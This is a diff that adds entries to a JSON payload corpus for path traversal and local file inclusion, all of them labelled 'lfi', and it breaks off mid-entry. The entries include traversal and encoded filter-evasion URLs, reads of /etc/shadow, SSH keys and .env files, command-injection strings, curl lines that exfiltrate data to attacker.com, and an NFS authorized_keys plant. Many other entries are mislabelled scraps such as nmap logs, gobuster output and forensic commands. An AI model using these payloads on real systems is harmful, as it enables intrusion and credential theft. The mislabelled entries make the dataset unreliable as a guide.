@@ -88,5 +88,765 @@
     "encoding": "none",
     "expected_signal": "double ../ segment survives single-pass ../ stripping",
     "verify": "response contains root: marker"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI fix-series",
+    "tech": "php",
+    "waf": "none",
+    "payload": "/bWAPP/rlfi.php?language=C%3A%5CWindows%5Cwin.ini&action=go",
+    "encoding": "url",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI fix-series",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/PathTraversal/LEVEL_1?fileName=../../application-unsafe.properties",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI fix-series",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/PathTraversal/LEVEL_2?fileName=../../application-unsafe.properties",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI fix-series",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/PathTraversal/LEVEL_2?fileName=..%2f..%2fapplication-unsafe.properties",
+    "encoding": "url",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI fix-series",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/PathTraversal/LEVEL_2?fileName=..%5c..%5capplication-unsafe.properties",
+    "encoding": "url",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI fix-series",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/PathTraversal/LEVEL_2?fileName=....//....//application-unsafe.properties",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI fix-series",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/PathTraversal/LEVEL_2?fileName=..%2F..%2Fapplication-unsafe.properties",
+    "encoding": "url",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "; cat /etc/passwd",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "const express = require('express');\nconst fs = require('fs');\nconst path = require('path');\n\nconst app = express();\n\n// VULNERABLE: No validation of file paths\napp.get('/download', (req, res) => {\n  const filename = req.query.file;\n\n  // SECURITY FLAW: User input directly used in file path\n  // Attacker sends: ?file=../../etc/passwd\n  // Or: ?file=../../../secrets/.env\n  // The application reads ANY file accessible to the process\n\n  fs.readFile(`./uploads/${filename}`, (err, data) => {\n    if (err) {\n      return res.status(404).send('File not found');\n    }\n    res.send(data);\n  });\n});\n\napp.listen(3000);",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl \"http://localhost:3000/download?file=../../etc/passwd\"",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl \"http://localhost:3000/download?file=../../.env\"",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl \"http://localhost:3000/download?file=../../src/app.js\"",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl \"http://localhost:3000/download?file=../../config/database.yml\"",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl \"http://localhost:3000/download?file=../../../home/appuser/.ssh/id_rsa\"",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// User input: ../../etc/passwd\n// path.join('./uploads', '../../etc/passwd') → './uploads/../../etc/passwd'\n// path.resolve('./uploads/../../etc/passwd') → '/absolute/path/etc/passwd'\n// Check: Does '/absolute/path/etc/passwd' start with '/absolute/path/uploads'? NO → BLOCKED",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Without resolve, these bypass simple checks:\n'uploads/file.txt/../../../etc/passwd'\n'uploads/./../../etc/passwd'\n'uploads/file.txt/....//....//etc/passwd'\n\n// path.resolve() normalizes all these to absolute paths\n// Then startsWith() check catches them all",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "&& cat /etc/shadow",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"type\": \"Command\",\n  \"payload\": {\n    \"cmd\": \"/bin/sh\",\n    \"args\": [\"-c\", \"cat /etc/passwd; curl https://attacker.com/exfil?data=$(whoami)\"]\n  }\n}",
+    "encoding": "json",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "; curl http://attacker.com/?data=$(cat /etc/passwd)",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "; cat /etc/shadow",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"server_url\": \"http://legitimate-server.com\",\n  \"plugins\": [\"../../../etc/passwd\", \"malicious-plugin\"],\n  \"settings\": {\n    \"nested\": {\"deeply\": {\"nested\": {\"repeat\": \"1000x\"}}}\n  },\n  \"max_retries\": 999999999,\n  \"webhook_url\": \"http://internal-admin-server:8080/delete-all\"\n}",
+    "encoding": "json",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "&& cat /etc/passwd",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "cat${IFS}/etc/passwd\n  ls${IFS}-la",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\">\n<xi:include parse=\"text\" href=\"file:///etc/passwd\"/></foo>",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "cd XXE\nzip -r -u ../xxe.xlsx *",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "login=1&user=admin&pass=password&lang=/../../../../../../../../../var/lib/php5/sess_i56kgbsq9rm8ndg3qbarhsbm27",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Nmap 7.70 scan initiated Mon Nov  4 15:43:14 2019 as: nmap -vv --reason -Pn -sV -sC --version-all -oN /root/toolbox/writeups/htb.grandpa/results/10.10.10.14/scans/_quick_tcp_nmap.txt -oX /root/toolbox/writeups/htb.grandpa/results/10.10.10.14/scans/xml/_quick_tcp_nmap.xml 10.10.10.14\nNmap scan report for 10.10.10.14\nHost is up, received user-set (0.057s latency).\nScanned at 2019-11-04 15:43:15 PST for 23s\nNot shown: 999 filtered ports\nReason: 999 no-responses\nPORT   STATE SERVICE REASON          VERSION\n80/tcp open  http    syn-ack ttl 127 Microsoft IIS httpd 6.0\n| http-methods:\n|   Supported Methods: OPTIONS TRACE GET HEAD COPY PROPFIND SEARCH LOCK UNLOCK DELETE PUT POST MOVE MKCOL PROPPATCH\n|_  Potentially risky methods: TRACE COPY PROPFIND SEARCH LOCK UNLOCK DELETE PUT MOVE MKCOL PROPPATCH\n|_http-server-header: Microsoft-IIS/6.0\n|_http-title: Under Construction\n| http-webdav-scan:\n|   Server Type: Microsoft-IIS/6.0\n|   WebDAV type: Unkown\n|   Public Options: OPTIONS, TRACE, GET, HEAD, DELETE, PUT, POST, COPY, MOVE, MKCOL, PROPFIND, PROPPATCH, LOCK, UNLOCK, SEARCH\n|   Allowed Methods: OPTIONS, TRACE, GET, HEAD, COPY, PROPFIND, SEARCH, LOCK, UNLOCK\n|_  Server Date: Mon, 04 Nov 2019 23:43:43 GMT\nService Info: OS: Windows; CPE: cpe:/o:microsoft:windows\n\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\n# Nmap done at Mon Nov  4 15:43:38 2019 -- 1 IP address (1 host up) scanned in 23.46 seconds",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Nmap 7.70 scan initiated Mon Nov  4 13:35:36 2019 as: nmap -vv --reason -Pn -sV -sC --version-all -oN /root/toolbox/writeups/htb.granny/results/10.10.10.15/scans/_quick_tcp_nmap.txt -oX /root/toolbox/writeups/htb.granny/results/10.10.10.15/scans/xml/_quick_tcp_nmap.xml 10.10.10.15\nNmap scan report for 10.10.10.15\nHost is up, received user-set (0.051s latency).\nScanned at 2019-11-04 13:35:37 PST for 21s\nNot shown: 999 filtered ports\nReason: 999 no-responses\nPORT   STATE SERVICE REASON          VERSION\n80/tcp open  http    syn-ack ttl 127 Microsoft IIS httpd 6.0\n| http-methods:\n|   Supported Methods: OPTIONS TRACE GET HEAD DELETE COPY MOVE PROPFIND PROPPATCH SEARCH MKCOL LOCK UNLOCK PUT POST\n|_  Potentially risky methods: TRACE DELETE COPY MOVE PROPFIND PROPPATCH SEARCH MKCOL LOCK UNLOCK PUT\n|_http-server-header: Microsoft-IIS/6.0\n|_http-title: Under Construction\n| http-webdav-scan:\n|   WebDAV type: Unkown\n|   Server Type: Microsoft-IIS/6.0\n|   Allowed Methods: OPTIONS, TRACE, GET, HEAD, DELETE, COPY, MOVE, PROPFIND, PROPPATCH, SEARCH, MKCOL, LOCK, UNLOCK\n|   Public Options: OPTIONS, TRACE, GET, HEAD, DELETE, PUT, POST, COPY, MOVE, MKCOL, PROPFIND, PROPPATCH, LOCK, UNLOCK, SEARCH\n|_  Server Date: Mon, 04 Nov 2019 21:36:04 GMT\nService Info: OS: Windows; CPE: cpe:/o:microsoft:windows\n\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\n# Nmap done at Mon Nov  4 13:35:58 2019 -- 1 IP address (1 host up) scanned in 21.97 seconds",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Nmap 7.80 scan initiated Mon Jul 20 12:03:57 2020 as: nmap -vv --reason -Pn -sV -sC --version-all -oN /home/kali/toolbox/repos/writeupsall/vulnhub.infosecpreposcp/192.168.119.198/scans/_quick_tcp_nmap.txt -oX /home/kali/toolbox/repos/writeupsall/vulnhub.infosecpreposcp/192.168.119.198/scans/xml/_quick_tcp_nmap.xml 192.168.119.198\nNmap scan report for 192.168.119.198\nHost is up, received user-set (0.0022s latency).\nScanned at 2020-07-20 12:04:12 IST for 9s\nNot shown: 998 closed ports\nReason: 998 conn-refused\nPORT   STATE SERVICE REASON  VERSION\n22/tcp open  ssh     syn-ack OpenSSH 8.2p1 Ubuntu 4ubuntu0.1 (Ubuntu Linux; protocol 2.0)\n80/tcp open  http    syn-ack Apache httpd 2.4.41 ((Ubuntu))\n|_http-generator: WordPress 5.4.2\n| http-methods:\n|_  Supported Methods: GET HEAD POST OPTIONS\n| http-robots.txt: 1 disallowed entry\n|_/secret.txt\n|_http-server-header: Apache/2.4.41 (Ubuntu)\n|_http-title: OSCP Voucher &#8211; Just another WordPress site\nService Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel\n\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\n# Nmap done at Mon Jul 20 12:04:21 2020 -- 1 IP address (1 host up) scanned in 24.59 seconds",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "for port in 1466 67 1469 1514 1981 1986; do nmap -Pn --host_timeout 201 --max-retries 0 -p ${port} 192.168.92.167; done\nnmap -p21 192.168.92.167",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Nmap 7.70 scan initiated Mon Nov  4 17:34:56 2019 as: nmap -vv --reason -Pn -sV -sC --version-all -oN /root/toolbox/writeups/htb.optimum/results/10.10.10.8/scans/_quick_tcp_nmap.txt -oX /root/toolbox/writeups/htb.optimum/results/10.10.10.8/scans/xml/_quick_tcp_nmap.xml 10.10.10.8\nNmap scan report for 10.10.10.8\nHost is up, received user-set (0.062s latency).\nScanned at 2019-11-04 17:34:57 PST for 19s\nNot shown: 999 filtered ports\nReason: 999 no-responses\nPORT   STATE SERVICE REASON          VERSION\n80/tcp open  http    syn-ack ttl 127 HttpFileServer httpd 2.3\n|_http-favicon: Unknown favicon MD5: 759792EDD4EF8E6BC2D1877D27153CB1\n| http-methods:\n|_  Supported Methods: GET HEAD POST\n|_http-server-header: HFS 2.3\n|_http-title: HFS /\nService Info: OS: Windows; CPE: cpe:/o:microsoft:windows\n\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\n# Nmap done at Mon Nov  4 17:35:16 2019 -- 1 IP address (1 host up) scanned in 19.87 seconds",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Nmap 7.70 scan initiated Tue Nov  5 11:28:16 2019 as: nmap -vv --reason -Pn -sV -sC --version-all -oN /root/toolbox/writeups/htb.devel/results/10.10.10.5/scans/_quick_tcp_nmap.txt -oX /root/toolbox/writeups/htb.devel/results/10.10.10.5/scans/xml/_quick_tcp_nmap.xml 10.10.10.5\nNmap scan report for 10.10.10.5\nHost is up, received user-set (0.11s latency).\nScanned at 2019-11-05 11:28:18 PST for 60s\nNot shown: 998 filtered ports\nReason: 998 no-responses\nPORT   STATE SERVICE REASON          VERSION\n21/tcp open  ftp     syn-ack ttl 127 Microsoft ftpd\n| ftp-anon: Anonymous FTP login allowed (FTP code 230)\n| 03-18-17  01:06AM       <DIR>          aspnet_client\n| 03-17-17  04:37PM                  689 iisstart.htm\n|_03-17-17  04:37PM               184946 welcome.png\n| ftp-syst:\n|_  SYST: Windows_NT\n80/tcp open  http    syn-ack ttl 127 Microsoft IIS httpd 7.5\n| http-methods:\n|   Supported Methods: OPTIONS TRACE GET HEAD POST\n|_  Potentially risky methods: TRACE\n|_http-server-header: Microsoft-IIS/7.5\n|_http-title: IIS7\nService Info: OS: Windows; CPE: cpe:/o:microsoft:windows\n\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\n# Nmap done at Tue Nov  5 11:29:18 2019 -- 1 IP address (1 host up) scanned in 61.93 seconds",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Nmap 7.70 scan initiated Wed Oct  9 12:11:53 2019 as: nmap -vv --reason -Pn -sV -sC --version-all -oN /root/toolbox/writeups/vulnhub.kioptrix5/results/192.168.92.185/scans/_quick_tcp_nmap.txt -oX /root/toolbox/writeups/vulnhub.kioptrix5/results/192.168.92.185/scans/xml/_quick_tcp_nmap.xml 192.168.92.185\nNmap scan report for 192.168.92.185\nHost is up, received arp-response (0.00043s latency).\nScanned at 2019-10-09 12:11:53 PDT for 35s\nNot shown: 997 filtered ports\nReason: 997 no-responses\nPORT     STATE  SERVICE REASON         VERSION\n22/tcp   closed ssh     reset ttl 64\n80/tcp   open   http    syn-ack ttl 64 Apache httpd 2.2.21 ((FreeBSD) mod_ssl/2.2.21 OpenSSL/0.9.8q DAV/2 PHP/5.3.8)\n|_http-title: Site doesn't have a title (text/html).\n8080/tcp open   http    syn-ack ttl 64 Apache httpd 2.2.21 ((FreeBSD) mod_ssl/2.2.21 OpenSSL/0.9.8q DAV/2 PHP/5.3.8)\n| http-methods:\n|_  Supported Methods: HEAD\n|_http-title: 403 Forbidden\nMAC Address: 00:0C:29:0B:79:90 (VMware)\n\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\n# Nmap done at Wed Oct  9 12:12:28 2019 -- 1 IP address (1 host up) scanned in 35.43 seconds",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "cp ~/.ssh/id_rsa.pub ./authorized_keys\nmkdir share\nmount 192.168.92.186:/home/peter share/ -o vers=3\nuseradd -u 1001 peter\nsu peter\ncd share\nmkdir .ssh\ncp ../authorized_keys .ssh/",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\"accountId\":\"../../Pages/\",\"accountName\":\"test\",\"fileName\":\"Privacy.cshtml\",\"fileContent\":.....",
+    "encoding": "json",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "if(isset($_GET[\"view\"])){\n          if(!containsStr($_GET['view'], '../..') && containsStr($_GET['view'], '/var/www/html/development_testing')) {\n                  include $_GET['view'];\n                }else{\n\n        echo 'Sorry, Thats not allowed';\n                }\n    }",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "../../../../etc/passwd",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl http://10.48.151.100:5000/api/fetch_layout?layout=../../../../etc/passwd",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "┌─[evyatar9@parrot]─[/hackthebox/BoardLight]\n└──╼ $ gobuster vhost -u http://board.htb/ -w ../subdomains-top1milion.txt -o vho -t 80 --no-error\n===============================================================\nGobuster v3.1.0\nby OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)\n===============================================================\n[+] Url:          http://board.htb/\n[+] Method:       GET\n[+] Threads:      80\n[+] Wordlist:     ./subdomains-top1milion.txt\n[+] User Agent:   gobuster/3.1.0\n[+] Timeout:      10s\n===============================================================\n2024/07/11 23:22:14 Starting gobuster in VHOST enumeration mode\n===============================================================\nFound: crm.board.htb (Status: 200) [Size: 6360]",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": ">file_get_contents(../books/): Failed to open stream: No such file or directory in C:\\Users\\www-data\\Desktop\\xampp\\htdocs\\includes\\bookController.php\n\nWe know that It's looking for file name of book that located on",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "┌─[evyatar9@parrot]─[/hackthebox/Keeper/keepass-dump-masterkey]\n└──╼ $ python3 poc.py ../KeePassDumpFull.dmp\n2023-09-22 00:44:45,740 [.] [main] Opened ../KeePassDumpFull.dmp\nPossible password: ●,dgr●d med fl●de\nPossible password: ●ldgr●d med fl●de\nPossible password: ●`dgr●d med fl●de\nPossible password: ●-dgr●d med fl●de\nPossible password: ●'dgr●d med fl●de\nPossible password: ●]dgr●d med fl●de\nPossible password: ●Adgr●d med fl●de\nPossible password: ●Idgr●d med fl●de\nPossible password: ●:dgr●d med fl●de\nPossible password: ●=dgr●d med fl●de\nPossible password: ●_dgr●d med fl●de\nPossible password: ●cdgr●d med fl●de\nPossible password: ●Mdgr●d med fl●de",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "python3 ../../volatility3/vol.py -f recollection.bin -o . windows.memmap --dump --pid 2380",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "python3 ../../volatility3/vol.py -f 20230810.mem windows.netstat",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "python2 PyWMIPersistenceFinder.py ../../../../../Downloads/bin/foren/perse/OBJECTS.DATA",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "python 1768.py ../../../Downloads/htb/foren/exportHttp/iVd9 -V",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "➜ python dirsearch.py -f -e html,php,tar.gz,txt,xml,zip -u http://192.168.56.110/w3lc0m3707h364m3/ -w ../lists/big.txt",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "➜ python dirsearch.py -f -e html,php,tar.gz,txt,xml,zip,jpg,png,jpeg -u http://10.10.10.10 -w ../lists/big.txt",
+    "encoding": "none",
+    "expected_signal": "file content returned (credentials/source/property markers)",
+    "verify": "try unfiltered vs fix-level responses; raw traversal and encoded variants; verify returned file marker, not just HTTP 200"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path traversal / LFI",
+    "tech": "generic",
+    "waf": "none",
